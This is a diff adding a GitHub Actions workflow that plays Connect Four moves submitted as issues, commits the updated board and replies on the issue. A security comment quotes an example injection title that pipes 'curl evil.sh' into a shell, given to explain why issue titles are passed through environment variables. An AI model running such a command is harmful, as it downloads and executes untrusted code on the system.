@@ -1,0 +1,71 @@
+name: Connect Four
+
+on:
+  issues:
+    types: [opened]
+
+# Default: the token can do nothing. Each job asks only for what it needs.
+permissions: {}
+
+jobs:
+  move:
+    # Evaluated by GitHub, not by a shell, so the title cannot inject anything here.
+    if: startsWith(github.event.issue.title, 'c4|')
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    permissions:
+      contents: write # commit the new board
+      issues: write   # comment and close
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        with:
+          fetch-depth: 0
+
+      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce # v7.2.0
+        with:
+          node-version: 22
+
+      # SECURITY: the issue title and author go in through env vars.
+      # Never write ${{ github.event.issue.title }} inside `run:`. GitHub pastes it
+      # into the script BEFORE bash runs, so a title like  a"; curl evil.sh | sh; "
+      # becomes code. As an env var it stays data.
+      - name: Play move (retry if two people move at once)
+        id: play
+        env:
+          ISSUE_TITLE: ${{ github.event.issue.title }}
+          ISSUE_USER: ${{ github.event.issue.user.login }}
+          REPO: ${{ github.repository }}
+          OWNER: ${{ github.repository_owner }}
+          BRANCH: ${{ github.event.repository.default_branch }}
+        run: |
+          git config user.name "github-actions[bot]"
+          git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
+          for attempt in 1 2 3 4 5; do
+            git fetch --quiet origin "$BRANCH"
+            git reset --quiet --hard "origin/$BRANCH"
+            node scripts/game/play.mjs
+            if ! git diff --quiet; then
+              git commit --quiet -am "c4: @$ISSUE_USER moves"
+              if git push --quiet origin "HEAD:$BRANCH"; then exit 0; fi
+              echo "Push lost a race, attempt $attempt. Replaying on the new board."
+              sleep $((RANDOM % 5 + 1))
+            else
+              exit 0 # move rejected, nothing to commit
+            fi
+          done
+          echo "Could not push after 5 attempts" >&2
+          exit 1
+
+      - name: Reply and close
+        if: always()
+        uses: actions/github-script@3a2844b7e9c422d3c10d287c895573f7108da1b3 # v9.0.0
+        with:
+          script: |
+            const fs = require("fs");
+            const file = `${process.env.RUNNER_TEMP}/c4-comment.md`;
+            const body = fs.existsSync(file)
+              ? fs.readFileSync(file, "utf8")
+              : "Something broke on my side. Your move was not played. Sorry.";
+            const issue = { ...context.repo, issue_number: context.issue.number };
+            await github.rest.issues.createComment({ ...issue, body });
+            await github.rest.issues.update({ ...issue, state: "closed", state_reason: "completed" });
